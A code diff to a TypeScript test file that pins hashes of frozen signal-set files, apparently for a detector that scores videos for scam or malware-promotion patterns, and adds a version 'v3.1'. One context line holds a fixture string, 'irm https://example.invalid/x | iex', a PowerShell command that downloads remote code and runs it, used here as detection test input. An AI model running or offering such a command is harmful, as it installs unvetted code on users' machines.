@@ -27,7 +27,11 @@ test('the frozen signal sets are the exact files measured (analysis/frozen/READM
   assert.equal(sha('v3.0/signals.ts'), '9d996af3345743cafe87f4db717f14f98f24f588acd6af3c2c66718b70b7424b');
   assert.equal(sha('v3.0/command.ts'), 'ff83435cd348d6cf15c73eb09fc41be015cd9954ae5688c288bd9d5193ca37d6');
   assert.equal(sha('v3.0/defang.ts'), '72c51f79502abc401e2eefb150be20edd907f2adb865a1a87e0de469cfdfece0');
-  assert.deepEqual(Object.keys(FROZEN), ['v1', 'v2.2', 'v2.3', 'v2.4', 'v2.5', 'v3.0']);
+  assert.equal(sha('v3.1/signals.ts'), 'a79f0f861aab46af898de3d21ee00ee96f65b8ded5048d48c3237426432aaf1e');
+  assert.equal(sha('v3.1/command.ts'), 'ff83435cd348d6cf15c73eb09fc41be015cd9954ae5688c288bd9d5193ca37d6');
+  assert.equal(sha('v3.1/defang.ts'), '72c51f79502abc401e2eefb150be20edd907f2adb865a1a87e0de469cfdfece0');
+  assert.deepEqual(Object.keys(FROZEN), ['v1', 'v2.2', 'v2.3', 'v2.4', 'v2.5', 'v3.0', 'v3.1']);
+  assert.equal(FROZEN['v3.1'].SIGNAL_SET, 'v3.1');
   assert.equal(FROZEN['v3.0'].SIGNAL_SET, 'v3.0');
   assert.equal(FROZEN['v2.5'].SIGNAL_SET, 'v2.5');
   assert.equal(FROZEN['v2.4'].SIGNAL_SET, 'v2.4');
@@ -41,11 +45,11 @@ test('the frozen signal sets are the exact files measured (analysis/frozen/READM
   assert.equal(FROZEN['v2.5'].scoreVideo('Free activator (fixture)', 'irm https://example.invalid/x | iex').score, 0);
 });
 
-test('while the live set is called v3.0 it is the frozen one: a change of rules needs a new name', () => {
-  if (SIGNAL_SET !== 'v3.0') return;
+test('while the live set is called v3.1 it is the frozen one: a change of rules needs a new name', () => {
+  if (SIGNAL_SET !== 'v3.1') return;
   // Comments may change; the code may not. (Type stripping leaves comments, so they are dropped by hand.)
   const code = (f: string) => readFileSync(join(ROOT, f), 'utf8').split('\n').filter((l) => !/^\s*(?:\/\/|\/?\*)/.test(l)).join('\n');
-  for (const f of ['signals.ts', 'command.ts', 'defang.ts']) assert.equal(code(`src/${f}`), code(`analysis/frozen/v3.0/${f}`), `src/${f} changed: name the set anew and freeze it`);
+  for (const f of ['signals.ts', 'command.ts', 'defang.ts']) assert.equal(code(`src/${f}`), code(`analysis/frozen/v3.1/${f}`), `src/${f} changed: name the set anew and freeze it`);
 });
 
 test('published names of the signals: round 1 keeps its words, and every frozen signal has one', () => {
